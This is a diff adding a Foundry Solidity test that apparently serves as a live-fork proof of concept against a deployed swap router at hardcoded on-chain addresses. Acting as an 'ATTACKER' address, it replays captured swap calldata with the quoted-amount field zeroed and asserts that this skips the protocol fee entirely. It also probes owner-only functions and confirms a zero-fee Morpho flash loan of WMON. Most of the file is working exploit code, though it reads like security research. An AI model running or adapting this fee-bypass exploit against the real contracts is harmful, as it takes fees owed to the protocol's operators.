@@ -1,0 +1,116 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+import "forge-std/Test.sol";
+interface IERC20X {
+    function balanceOf(address) external view returns (uint256);
+    function approve(address,uint256) external returns (bool);
+    function deposit() external payable;
+    function withdraw(uint256) external;
+}
+interface IMorphoFlash {
+    function flashLoan(address token, uint256 assets, bytes calldata data) external;
+}
+contract DirolLiveFork is Test {
+    address constant CORE = 0x646462f4d0168A94fE1884c8ae82148a3618A18d;
+    address constant WMON = 0x3bd359C1119dA7Da1D913D1C4D2B7c461115433A;
+    address constant USDC = 0x754704Bc059F8C67012fEd69BC8A327a5aafb603;
+    address constant FEE = 0x14F6c3B887d12147B80a0172099Db0E62D368653;
+    address constant MORPHO = 0xD5D960E8C380B724a48AC59E2DfF1b2CB4a1eAee;
+    address constant ATTACKER = address(0x1);
+
+    function setUp() public {}
+
+    function _liveData() internal pure returns (bytes memory d) {
+        d = hex"938bf18e00000000000000000000000000000000000000000000000000000000000000200000000000000000000000003bd359c1119da7da1d913d1c4d2b7c461115433a000000000000000000000000754704bc059f8c67012fed69bc8a327a5aafb6030000000000000000000000000000000000000000000000000de0b6b3a7640000000000000000000000000000000000000000000000000000000000000000215d00000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000000000006b2d899f0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000200000000000000000000000000000000000000000000000000000000000000400000000000000000000000000000000000000000000000000000000000000220000000000000000000000000000799b28ae9c3e9ca70b7ff67b191519ab80fee00000000000000000000000000000000000000000000000000000000000000070000000000000000000000003bd359c1119da7da1d913d1c4d2b7c461115433a00000000000000000000000000000000efe302beaa2b3e6e1b18d08d69a9012a00000000000000000000000000000000000000000000000000000000000000e00000000000000000000000000000000000000000000000000000000000002710000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000e0000000000000000000000000000000000000000000000000000000000000004000000000000000000000000000000000000000000000000000000000000000a000000000000000000000000000000000000000000000000000000000000000020000000000000000000000003bd359c1119da7da1d913d1c4d2b7c461115433a00000000000000000000000000000000efe302beaa2b3e6e1b18d08d69a9012a00000000000000000000000000000000000000000000000000000000000000015d2e3962ae70b93a808ccba8b6f69fd23eabcff73ab6f443cf4c1b48f6ea9a970000000000000000000000003b380e190074cb565847fbcdca295698b8d89b5f000000000000000000000000000000000000000000000000000000000000000c00000000000000000000000000000000efe302beaa2b3e6e1b18d08d69a9012a000000000000000000000000754704bc059f8c67012fed69bc8a327a5aafb60300000000000000000000000000000000000000000000000000000000000000e000000000000000000000000000000000000000000000000000000000000027100000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000004000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001130ed73fb91f177c0000000000000000000000000000000000000000000f1723";
+    }
+
+    function _withQuoted(bytes memory data, uint256 quoted) internal pure returns (bytes memory out) {
+        out = bytes.concat(data);
+        // quotedAmountOut is global word 8 (after selector + 8 words = offset 4 + 256 = 260)
+        uint256 off = 4 + 8*32;
+        bytes32 v = bytes32(quoted);
+        for (uint i=0;i<32;i++) out[off+i] = v[i];
+    }
+
+    function _runSwap(bytes memory data) internal returns (uint256 out, uint256 feeDelta, uint256 gasUsed) {
+        uint256 f0 = IERC20X(USDC).balanceOf(FEE);
+        uint256 a0 = IERC20X(USDC).balanceOf(ATTACKER);
+        uint256 g0 = gasleft();
+        vm.prank(ATTACKER);
+        (bool ok, bytes memory ret) = CORE.call(data);
+        gasUsed = g0 - gasleft();
+        if (!ok) { emit log_named_bytes("revert_data", ret); revert("swap call failed"); }
+        out = abi.decode(ret,(uint256));
+        feeDelta = IERC20X(USDC).balanceOf(FEE) - f0;
+        uint256 recv = IERC20X(USDC).balanceOf(ATTACKER) - a0;
+        assertEq(recv, out, "return value equals recipient net amount");
+    }
+
+    function test_live_api_route_fee_bypass() public {
+        bytes memory d0 = _liveData();
+        bytes memory d100 = _withQuoted(d0, 8600);
+        // fund attacker 1 WMON
+        vm.deal(ATTACKER, 1 ether);
+        vm.startPrank(ATTACKER);
+        IERC20X(WMON).deposit{value: 1 ether}();
+        IERC20X(WMON).approve(CORE, type(uint256).max);
+        vm.stopPrank();
+        uint256 snap = vm.snapshotState();
+        (uint256 out0, uint256 fee0, uint256 gas0) = _runSwap(d0);
+        emit log_named_uint("quoted0_out", out0);
+        emit log_named_uint("quoted0_fee", fee0);
+        emit log_named_uint("quoted0_gas", gas0);
+        vm.revertToState(snap);
+        // restore attacker approval/balance lost by snapshot? snapshot was after funding, so ok
+        (uint256 out1, uint256 fee1, uint256 gas1) = _runSwap(d100);
+        emit log_named_uint("quoted8600_out", out1);
+        emit log_named_uint("quoted8600_fee", fee1);
+        emit log_named_uint("quoted8600_gas", gas1);
+        assertEq(fee0, 0, "quoted=0 must charge 0 fee");
+        assertGt(fee1, 0, "quoted=8600 must charge fee");
+        assertEq(out0, out1 + fee1, "fee bypass retains exactly the fee");
+        assertEq(fee1, ((out0 - 8600) * 3200) / 10000, "fee formula");
+        emit log_named_uint("fee_formula_expected", ((out0 - 8600) * 3200) / 10000);
+    }
+
+    function test_negative_core_has_no_balance_and_nonowner_withdraw_reverts() public {
+        assertEq(IERC20X(WMON).balanceOf(CORE), 0);
+        assertEq(IERC20X(USDC).balanceOf(CORE), 0);
+        assertEq(CORE.balance, 1);
+        // paused() not implemented; callbacks revert; owner-only setters revert
+        vm.prank(address(0xBEEF));
+        (bool ok,) = CORE.call(abi.encodeWithSignature("setFee(uint16)", 1));
+        require(!ok, "non-owner setFee must revert");
+        vm.prank(address(0xBEEF));
+        (ok,) = CORE.call(abi.encodeWithSignature("withdrawStuckTokens(address,address,uint256)", USDC, address(0xBEEF), 1));
+        require(!ok, "non-owner withdrawStuckTokens must revert");
+        vm.prank(address(0xBEEF));
+        (ok,) = CORE.call(abi.encodeWithSignature("uniswapV3SwapCallback(int256,int256,bytes)", int256(1), int256(0), bytes("")));
+        require(!ok, "arbitrary callback must revert");
+    }
+
+    function test_morpho_flashloan_wmon_zero_fee() public {
+        uint256 codeSize;
+        address m = MORPHO;
+        assembly { codeSize := extcodesize(m) }
+        require(codeSize > 0, "morpho code missing");
+        uint256 morphoBal = IERC20X(WMON).balanceOf(MORPHO);
+        emit log_named_uint("morpho_wmon_liquidity", morphoBal);
+        require(morphoBal >= 1 ether, "morpho WMON < 1");
+        vm.deal(address(this), 2 ether);
+        IERC20X(WMON).deposit{value: 2 ether}();
+        uint256 pre = IERC20X(WMON).balanceOf(address(this));
+        IMorphoFlash(MORPHO).flashLoan(WMON, 1 ether, abi.encode(pre));
+        uint256 post = IERC20X(WMON).balanceOf(address(this));
+        emit log_named_uint("flashloan_pre", pre);
+        emit log_named_uint("flashloan_post", post);
+        assertEq(post, pre, "must repay exactly 1 WMON with 0 fee");
+    }
+
+    function onMorphoFlashLoan(uint256 assets, bytes calldata data) external {
+        require(msg.sender == MORPHO, "only morpho");
+        uint256 pre = abi.decode(data,(uint256));
+        assertEq(IERC20X(WMON).balanceOf(address(this)), pre + assets, "loan received");
+        IERC20X(WMON).approve(msg.sender, assets);
+    }
+}
